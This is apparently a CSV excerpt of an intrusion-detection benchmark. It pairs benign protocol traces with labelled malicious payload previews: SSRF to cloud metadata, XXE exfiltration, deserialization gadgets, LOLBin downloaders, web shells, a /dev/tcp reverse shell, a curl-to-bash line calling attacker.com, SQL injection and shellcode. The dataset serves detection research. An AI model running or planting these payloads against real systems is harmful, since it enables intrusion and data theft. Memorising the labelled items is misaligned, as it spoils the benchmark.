+CORE-BEN-043,0,Benign,Benign_JSON_Telemetry,SentinelX_Worker_Telemetry,core_dataset,c8eee66e693cc759a61cd826c15c7e75c7ab2ac5e5daf00128aa27d4744fcf69,42,Standard_Protocol_Curation,MIT,"{""status"": ""ok"", ""db_status"": ""connected""}"
+CORE-BEN-044,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,f7a0448ea8cbc0d766e587d3496974562cd35b4617a1a0b3ed76a4fa4afb3073,51,Standard_Protocol_Curation,Public_Domain_RFC,"{""action"": ""view_dashboard"", ""user_id"": ""usr-8812""}"
+CORE-BEN-045,0,Benign,Benign_Standard_Protocol,RFC_Standards_Trace,core_dataset,3eceb421ea4dff72ad61a3586ce00b0ed148e79f3c68134674d3396f28923c6c,52,Standard_Protocol_Curation,Public_Domain_RFC,"{""filter"": {""date_range"": ""24h"", ""severity"": ""all""}}"
+OOD-MAL-001,1,Malicious,SSRF_AWS_IMDSv1,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,ae920fbd333c51ea396458d369be3e6ec663318ca4efee353f079d897c577380,99,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /proxy?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/...
+OOD-MAL-002,1,Malicious,SSRF_AWS_IMDSv2,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,667f81eec923a38290beddecccd5cd71a48bfeb58cdeca6f347cdd927b5f8135,96,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"PUT /latest/api/token HTTP/1.1
+Host: 169.254.169.254
+X-aws-ec2-metadata-token-tt..."
+OOD-MAL-003,1,Malicious,SSRF_GCP_Metadata,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,8fc768edcfbdddfc0bc96f4c991d0b3cd858446a57bbe035468bd5b30c1fc576,164,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /fetch HTTP/1.1
+{""url"": ""http://metadata.google.internal/computeMetadata/v1..."
+OOD-MAL-004,1,Malicious,SSRF_Azure_Metadata,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,7436a6b5c400d96171dbb84032aa5d744786e3b8edfd1e4cde724a09b14f2267,108,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /api/curl?target=http://169.254.169.254/metadata/instance?api-version=2021-0...
+OOD-MAL-005,1,Malicious,SSRF_Oracle_Cloud,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,67447e3ef9c5e4f58c97544bcd7009abd4f9fce2a3d12e5b05fb0b18365eca7c,66,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /v1/fetch?url=http://169.254.169.254/opc/v1/instance/ HTTP/1.1
+OOD-MAL-006,1,Malicious,SSRF_Docker_Socket,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,3057bf34ff78acc8a9a9529f2b2d93002e00c8b170c968d1712374820de8f13a,73,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /api/curl?target=http://127.0.0.1:2375/v1.24/containers/json HTTP/1.1
+OOD-MAL-007,1,Malicious,SSRF_Kubelet_Unauth,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,d8d6a2f62e163da72aae115770f1574114168d727728115584b6f5ff85849c67,51,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /proxy?url=http://127.0.0.1:10255/pods HTTP/1.1
+OOD-MAL-008,1,Malicious,GraphQL_Introspection,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,4681292cc5b0f4eae27da620ba05df046b444b3fe1e5cb7845baf0ece660af2f,149,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /graphql HTTP/1.1
+Content-Type: application/json
+{""query"": ""query Introspec..."
+OOD-MAL-009,1,Malicious,GraphQL_Batching_DoS,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,f490b617898d38cccd0ca5baded3f87077d1be9543f01c476201115af8348965,170,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /graphql HTTP/1.1
+[{""query"": ""query { user(id: 1) { password } }""}, {""query..."
+OOD-MAL-010,1,Malicious,GraphQL_Nested_Depth_DoS,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,9da8b3fe4124b8d036f7c60f413e2d23638945d41d5dddd0ef7c2b3a43224fae,114,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /graphql HTTP/1.1
+{""query"": ""query { author { books { author { books { auth..."
+OOD-MAL-011,1,Malicious,GraphQL_Privilege_Escalation,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,2ef3c873bec7119ba722d9d81b915aa15b412fb6c3bfbf4d0ac7c7ce8e36a452,113,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /graphql HTTP/1.1
+{""query"": ""mutation { createAdmin(username: \""backdoor\"",..."
+OOD-MAL-012,1,Malicious,GraphQL_Field_Enumeration,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,278a991a328101c4a46f5b0b6635e105e59f9a417b1ea5d46b85ee4407e584a1,102,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /graphql HTTP/1.1
+{""query"": ""query { __type(name: \""User\"") { fields { name..."
+OOD-MAL-013,1,Malicious,GraphQL_Data_Exfil,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,3ecf2ef13e1885642f8a912f8efe6bcab9c848b00a01a11dfc27ec306d08696c,101,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /api/v1/gql HTTP/1.1
+{""query"": ""query { systemLogs(filter: { regex: \"".*\"" ..."
+OOD-MAL-014,1,Malicious,Redis_Crontab_Hijack,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,66f4001c821b690c682d22c77c4fb05f9d42df3fa88f1dccdf404500fcdabcd3,132,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"CONFIG SET dir /var/spool/cron/crontabs
+CONFIG SET dbfilename root
+SET payload ""..."
+OOD-MAL-015,1,Malicious,Redis_Lua_Sandbox_Escape,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,fc1707fcf0438414c31fcadcd50f138ce16ba75cf3d12df2f747872ec4c0fbee,47,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"EVAL ""return redis.call('set', 'key', 'val')"" 0"
+OOD-MAL-016,1,Malicious,MongoDB_NoSQL_Injection,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,76c3766fb8a256e45a8e3b7ebe105ecd99f86fcf813411babfc8a69ebd56c8b9,109,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /login HTTP/1.1
+Content-Type: application/json
+{""username"": {""$gt"": """"}, ""p..."
+OOD-MAL-017,1,Malicious,MongoDB_Where_Injection,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,83fe690049ebb59e43a6027411363f1caf2a60c6215d47fb076e28b5f626922a,67,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /users?filter[$where]=this.password.match(/.*/)&page=1 HTTP/1.1
+OOD-MAL-018,1,Malicious,Elasticsearch_Script_RCE,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,2c08ef72f59559d5622f71aaad4eaafea8184620c9ec92baa7f3ff2a3477100d,137,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /_search HTTP/1.1
+{""query"": {""script"": {""script"": ""java.lang.Math.class.for..."
+OOD-MAL-019,1,Malicious,CouchDB_Privilege_Escalation,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,65d1ca15dadd35102ded3b146535f344c8863a3311a919e76f2ca7a635015948,51,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"PUT /_config/admins/backdoor HTTP/1.1
+""password123"""
+OOD-MAL-020,1,Malicious,NoSQL_Regex_Exfil,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,46a2e587bbc068b2623717846b09b5eccbe9139b4adf827050d03e995af73548,100,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /api/v1/query HTTP/1.1
+{""collection"": ""finance"", ""selector"": {""salary"": {""$..."
+OOD-MAL-021,1,Malicious,XXE_Local_File_Disclosure,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,f07ca944c442719fe5feb29fd2fe2d5ee76f5eec6ff256e901158b6b69d29a7b,118,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"<?xml version=""1.0""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""file:///etc/shadow"">]><..."
+OOD-MAL-022,1,Malicious,XXE_Blind_OOB_Exfil,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,fa58ac807441dccbb6072234b88536545c38032c6246610423a6a4958f76fd83,97,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"<?xml version=""1.0""?><!DOCTYPE foo [<!ENTITY % dtd SYSTEM ""http://198.51.100.99/..."
+OOD-MAL-023,1,Malicious,XXE_PHP_Filter_Exfil,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,aba4f1b444dd7ca74e2e8c4cbb06861d1f98de9ac4883306ffccab23a3fceb65,137,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"<?xml version=""1.0""?><!DOCTYPE foo [<!ENTITY xxe SYSTEM ""php://filter/read=conve..."
+OOD-MAL-024,1,Malicious,XXE_Billion_Laughs_DoS,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,c18c87da52d50bd60f3bc0aaea35d48e7a6a7da435d1071ba828bff0c27105ed,169,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"<?xml version=""1.0""?><!DOCTYPE lolz [<!ENTITY lol ""lol""><!ELEMENT lolz (#PCDATA)..."
+OOD-MAL-025,1,Malicious,SVG_Stored_XSS_Payload,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,d5189941ccab38853797f5f244cc70fabc8fb7b9ac84f53dce3b6ccd9a5197f8,128,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"<svg xmlns=""http://www.w3.org/2000/svg"" xmlns:xlink=""http://www.w3.org/1999/xlin..."
+OOD-MAL-026,1,Malicious,XXE_Param_Entity_Exfil,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,c627c88628d661b538a0505bc1bfb1e634df778a1fc9f7279cdb3ae7a87e8b2f,147,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"<?xml version=""1.0"" encoding=""ISO-8859-1""?><!DOCTYPE foo [<!ELEMENT foo ANY ><!E..."
+OOD-MAL-027,1,Malicious,XXE_Expect_RCE,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,f61f29b84daa94afa17e2477642f282fe63c4c62c3113e4c5e64150ef21eba7a,93,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"<?xml version=""1.0""?><!DOCTYPE root [<!ENTITY test SYSTEM ""expect://id"">]><root>..."
+OOD-MAL-028,1,Malicious,Java_CommonsCollections_Gadget,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,3292ce618e01c871507dfbee8a3a8ff9ff04de2f4d13fe1dab2456258c2927de,112,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,rO0ABXNyABFqYXZhLnV0aWwuSGFzaE1hcAUr9HzICsYBAAFGAApsb2FkRmFjdG9ySQAJdGhyZXNob2xk...
+OOD-MAL-029,1,Malicious,JBoss_JMX_Serialized_Exploit,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,97499e57df13c2372bc7b7584ffff5563747f568d6d46200d59c240798cb18ea,111,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /invoker/JMXInvokerServlet HTTP/1.1
+Content-Type: application/octet-stream
+..."
+OOD-MAL-030,1,Malicious,Python_Pickle_RCE,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,cf42a1a8672eb9c69a43c4d4a04b29a9a2b9ac5f6955c5ea7b01e383b32fc96f,34,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"cos
+system
+(S'cat /etc/passwd'
+tR."
+OOD-MAL-031,1,Malicious,PHP_Object_Injection,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,6d94eacfd1c7b69d072d6e56d298efb39a8ab587b8af29a22770e544c36c15f9,52,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"O:8:""AppStore"":1:{s:8:""callback"";s:10:""phpinfo();"";}"
+OOD-MAL-032,1,Malicious,PyYAML_Deserialization_RCE,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,57f212122b7e2fed18401e06faed1da34e37127570e2d57e4c61870a28fd6f50,77,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"!!python/object/apply:os.system [""curl -s http://attacker.com/rev.sh | bash""]"
+OOD-MAL-033,1,Malicious,FastJSON_JNDI_Gadget,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,125f4f01495a36a9cb5cdb812bff8bae0779c480ecdcea771903c7f16cb98d7b,174,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /api/deserialize HTTP/1.1
+Content-Type: application/json
+{""@type"":""com.sun...."
+OOD-MAL-034,1,Malicious,DotNet_JsonNet_TypeRCE,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,c1b5934661847905b260226713f60178b6ab816ff92b3f1faa08a74ec6b0814b,310,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /api/v1/state HTTP/1.1
+{""$type"": ""System.Windows.Data.ObjectDataProvider, P..."
+OOD-MAL-035,1,Malicious,LOLBin_Certutil_Dropper,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,cef3777e0d9d25ec2db3e76152252c446e9663d67dd1509c8772a6608b3572ca,119,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,certutil.exe -urlcache -split -f http://185.220.101.99/beacon.dll %TEMP%\beacon....
+OOD-MAL-036,1,Malicious,LOLBin_BITSAdmin_Download,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,4af69c665c74399136abe66b7360a4512aa4f6bc18fad23e5505137781e664fc,102,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,bitsadmin /transfer backdoorJob /download /priority high http://evil.com/nc.exe ...
+OOD-MAL-037,1,Malicious,LOLBin_Ransomware_Shadow_Deletion,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,9db508daa6a6189ea6c6a8c67bbd8652fe393fed2f534afa1435023b1660c3df,88,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,vssadmin.exe delete shadows /all /quiet && bcdedit.exe /set {default} recoveryen...
+OOD-MAL-038,1,Malicious,LOLBin_WMIC_Remote_Process_Spawn,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,0797d73e8fafb2305255f9f9f1037760e17409f846d3d01f45c2baf98004568d,87,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"wmic.exe process call create ""powershell.exe -enc JABzAD0ATgBlAHcALQBPAGIAagBlAG..."
+OOD-MAL-039,1,Malicious,LOLBin_MSHTA_VBScript_Dropper,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,7f1432b0cca6361a06980c5a159f23a113d3631ad0a1c359a17e115d9a62831c,172,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"mshta.exe vbscript:Close(Execute(""CreateObject(""""Wscript.Shell"""").Run """"powershe..."
+OOD-MAL-040,1,Malicious,LOLBin_Regsvr32_Squiblydoo,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,7ead71d74c153ba854979b79f4728f176df3a9e51d6cfde7036c8908b278f486,67,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,regsvr32.exe /s /n /u /i:http://attacker.com/payload.sct scrobj.dll
+OOD-MAL-041,1,Malicious,LOLBin_HH_CHM_Execution,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,186fccaf53df7ec8e65bfe448b2edfb5c6c898459fd01010ba5ebdb79823c932,43,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,hh.exe http://198.51.100.99/chm_exploit.chm
+OOD-MAL-042,1,Malicious,WebShell_PHP_One_Liner,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,ea815f58ee5cb2c01c743befdbe9a8636641a220fb4452ba599b10d8ca1ba66a,30,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,<?php @eval($_POST['cmd']); ?>
+OOD-MAL-043,1,Malicious,WebShell_JSP_Execution,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,30426cd0dfcf1f7a1f983aa60bc6af84fa3c13761665cc1757b1c24f9d4f1158,61,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"<% Runtime.getRuntime().exec(request.getParameter(""cmd"")); %>"
+OOD-MAL-044,1,Malicious,WebShell_HTTP_Command_Dispatch,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,31b286f66c5c892ba81f93c3137b3cc9cdca53f5a39aefb22ec3b95139e020f9,60,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /uploads/shell.php HTTP/1.1
+cmd=whoami;cat%20/etc/issue"
+OOD-MAL-045,1,Malicious,WebShell_PHP_Assert_Eval,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,8e63730341d7818a4fd36991b5b2bec937d5b94144159f660defa97b8c35536a,35,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,<?php assert($_REQUEST['pass']); ?>
+OOD-MAL-046,1,Malicious,WebShell_C99_Variant,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,bc6d9862363f661343800924a4bd93b5742cdba60730376f6ae9fe34c4eced4a,60,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"c99shell_version=2.1;c99_login=""admin"";passthru($_GET['c']);"
+OOD-MAL-047,1,Malicious,Python_Dynamic_Compile_Eval,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,1b5de525ccb7b18e2ccbf4126128c167465cd5a713bd0c78c23a6cbd3d0fe7e1,87,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"eval(compile('''import os\nos.system('curl http://attacker.com')''','<string>','..."
+OOD-MAL-048,1,Malicious,Obfuscated_Eval_Shell,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,fa79729594d9b98aca735c1686a2877998428a4ab97a3f4d17da7d65301e6ed7,68,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"b4tman_eval_shell: system(""bash -i >& /dev/tcp/10.0.0.1/8080 0>&1"");"
+OOD-MAL-049,1,Malicious,PathTraversal_Double_Dot_Strip_Bypass,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,e9cac2e0ae53632a5bdfff7d1d308841b8bf9e2d5dbd5f4b2841630277d116b9,60,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /download.php?file=....//....//....//etc/passwd HTTP/1.1
+OOD-MAL-050,1,Malicious,PathTraversal_Double_URLEncode,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,773a34fed6458842d281888082048cb6d7275e83eccb3a92783ee46b836d08f1,69,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /image?path=%252e%252e%252f%252e%252e%252fetc%252fshadow HTTP/1.1
+OOD-MAL-051,1,Malicious,PathTraversal_UTF8_Overlong_Bypass,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,426565539a4ddb4fa7da86c2dd4cd823782100f93163f122c0661fcde19cd662,62,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /static/%c0%ae%c0%ae/%c0%ae%c0%ae/windows/win.ini HTTP/1.1
+OOD-MAL-052,1,Malicious,PathTraversal_Null_Byte_Truncation,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,1da20fb64af99fab610ddbf07b1e66ac0a001e7d73cb695d086f0ece3e6c8ad4,52,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /view?doc=../../../../etc/passwd%00.pdf HTTP/1.1
+OOD-MAL-053,1,Malicious,PathTraversal_Absolute_Traverse,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,15b2caa7678799bd5af7b3e2dbc98a75cb7626e8905869dde21c6593d503d094,54,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /logs?file=/var/log/../../../../etc/hosts HTTP/1.1
+OOD-MAL-054,1,Malicious,LFI_Proc_Self_Environ,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,b8a873b76aa06d1363c89a0d72e3618a96e0bc85dbad129536f19585da207653,59,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /app/render?template=file:///proc/self/environ HTTP/1.1
+OOD-MAL-055,1,Malicious,LFI_PHP_Input_Stream,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,dbf3180f772ab7528b1943fb7ac83d1e7ea3cf2971615f589fc678c7b9999b4c,70,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"GET /api/v1/load?template=php://input HTTP/1.1
+
+<?php system('id'); ?>"
+OOD-MAL-056,1,Malicious,SQLi_MSSQL_Time_Delay,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,3dd70272c27fa90653f3091a76801bb853d2dabf868e0e803b8501e99312ef1e,51,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /items?id=1'; WAITFOR DELAY '0:0:15'-- HTTP/1.1
+OOD-MAL-057,1,Malicious,SQLi_MySQL_Sleep_Heavy,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,5a92d816c616f295ee5d2518ca3145c581b5af843809faa4b041e64bb2f3d42b,64,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /items?id=1 AND (SELECT 9999 FROM (SELECT(SLEEP(10)))test)--
+OOD-MAL-058,1,Malicious,SQLi_PostgreSQL_Sleep,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,e7cbd24d0c0a414189f004a887e83fabce6837038fbd9a3f11992f8964306442,56,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /search?q=admin' AND 1=1 AND (SELECT pg_sleep(12))--
+OOD-MAL-059,1,Malicious,SQLi_Boolean_Blind_Exfil,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,c57d3c0b9362c7f548cbe206481040f35814df9193dc6a8e6fc563a14f39b256,94,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /profile?user=admin' AND ASCII(SUBSTRING((SELECT password FROM users LIMIT 1...
+OOD-MAL-060,1,Malicious,SQLi_Union_Concat_Dump,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,023bbb603a7ae4a46e6a6009b5040786336a846d4f1fd0118bcd5b147049623e,109,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /auth HTTP/1.1
+username=admin' UNION ALL SELECT NULL,NULL,CONCAT_WS(':',use..."
+OOD-MAL-061,1,Malicious,SQLi_Conditional_Subquery_Error,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,b9ba4f27b54f408937d143e4d4bff23dfa82560ee2350c3eb28ef6baea1a3d4c,74,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /api?order=(CASE WHEN (1=1) THEN 1 ELSE (SELECT 1 UNION SELECT 2) END)
+OOD-MAL-062,1,Malicious,SQLi_MSSQL_Xp_Cmdshell,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,53cd8b18a9df0907f9bd407a3367c9ed50df49932e3ec02af6907d391c09ff8a,61,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /api/v2/articles?sort=id;EXEC xp_cmdshell('whoami.exe')--
+OOD-MAL-063,1,Malicious,SQLi_Arithmetic_Tautology_Bypass,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,54b848b331f57e0e59d0bbeecba9a23b43578a091335d56ea945ab25c2e58a4c,50,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /rest?id=-1' OR 3*2>(2+1) AND 000333=000333 --
+OOD-MAL-064,1,Malicious,Shellcode_Linux_x86_Execve,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,c4cb61fb51d2bc6f381ad99b9805ddca0fab949afcd7441343380deaee23be57,128,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,\x90\x90\x90\x90\x90\x90\x90\x90\x31\xc0\x50\x68\x2f\x2f\x73\x68\x68\x2f\x62\x69...
+OOD-MAL-065,1,Malicious,Shellcode_NOP_Sled_Prologue,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,7f710eff7d9f2c47ad2f67961892a6ea5029cd485d2ded1ba86723f70692bd8b,96,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\x90\xeb\x1f\x5e\x89...
+OOD-MAL-066,1,Malicious,Shellcode_URL_Encoded_Ingress,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,dd0454c187fe6476da1b31863bd76aecd7c18c1d4f4bc9821c74349d41ace062,62,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /%90%90%90%90%90%90%90%90%31%c0%50%68%2f%2f%73%68 HTTP/1.1
+OOD-MAL-067,1,Malicious,BufferOverflow_FTP_Payload_Overflow,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,98dca88a6718a5a87ffc559b2fee6b86800412f90937c223b59cdcba1abed870,533,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,USER AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA...
+OOD-MAL-068,1,Malicious,Format_String_Memory_Write_Attack,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,86a21dc7740289564b06ba798e801797763723d1a6080b6787fded292d4a8fb2,24,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,%x%x%x%x%x%x%x%s%n%n%n%n
+OOD-MAL-069,1,Malicious,Metasploit_Reverse_TCP_Raw_Stager,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,75e7fd34b5f77bf8ef3947ac86397de756069fceea67b290e36db8b987904cf8,83,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,"POST /stager HTTP/1.1
+Content-Type: application/octet-stream
+üè   `å1ÀdP0"
+OOD-MAL-070,1,Malicious,SSH_Kex_Malformed_Buffer_Probe,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,707c07e67c5f73ecb3d48bd78867da6a3dda797329e1fb5514a109833eb6e428,307,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,SSH-2.0-OpenSSH_7.4\x00\x00\x00\x20\x00\x00\x00\x00\x90\x90\x90\x90\x90\x90\x90\...
+OOD-MAL-071,1,Malicious,Heap_Spray_Pattern_Fill,Public_CVE_Vulnerability_Corpus,out_of_distribution_benchmark,4c9cf622a07b3e1147be563b938922596be4cba68c572d10ffd1d959cf9a5a6c,4135,Curated_Adversarial_Exploit_PoC,MIT_Research_Use,GET /api?data=\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x41\x...
+OOD-BEN-001,0,Benign,Benign_TLS_1.3_Handshake,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,e9dfc67eb5be3f365cb0a0f60385bcc9324865c364c23c7940020dd4591b7205,144,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"ClientHello: TLS 1.3 (RFC 8446) CipherSuites=[TLS_AES_256_GCM_SHA384, TLS_CHACHA..."
+OOD-BEN-002,0,Benign,Benign_TLS_Server_Hello,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,bcc9f346da0cfd20961f8753ec31ff100600483a60f880b58daf2281a6541931,98,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,ServerHello: TLS 1.3 SelectedCipher=TLS_AES_256_GCM_SHA384 KeyShareGroup=X25519 ...
+OOD-BEN-003,0,Benign,Benign_OpenSSH_KexInit,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,ef070366fc94d787054fd18403601c9925dadb4292d50352322e3511ef6041cf,110,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"SSH-2.0-OpenSSH_8.9p1 Ubuntu-3ubuntu0.4
+KexAlgorithms: curve25519-sha256,diffie..."
+OOD-BEN-004,0,Benign,Benign_OAuth_JWKS_Key_Fetch,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,9c69c7907d2b7d5b15ea6631cd81897aee496c775a1889771101e19509a8ec9e,79,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /oauth2/v1/certs HTTP/1.1
+Host: www.googleapis.com
+Accept: application/json"
+OOD-BEN-005,0,Benign,Benign_JWT_Refresh_Token,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,c6e16ede126ab7fdcde14469e5b5e54c18d246f1a5f882028af3caaa5067b655,131,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"POST /api/v1/auth/refresh HTTP/1.1
+Content-Type: application/json
+{""refresh_toke..."
+OOD-BEN-006,0,Benign,Benign_Prometheus_Scraper,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,eee3ab85dee040b1909bd12cb9e0bf8a502a0b3548d412b33e4afb422286585d,113,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"GET /metrics HTTP/1.1
+Host: internal-node:9100
+User-Agent: Prometheus/2.48.0
+Acc..."
+OOD-BEN-007,0,Benign,Benign_OTel_gRPC_Trace,RFC_Standard_Protocol_Traces,out_of_distribution_benchmark,7210b3d28ecc5223e588ec8ec78877d5848785bc02a8ea12f5d1dd64d6d1b013,130,RFC_Compliant_Telemetry_Trace,Public_Domain_RFC,"POST /v1/traces HTTP/1.1
+Content-Type: application/x-protobuf
+traceparent: 00-4b..."
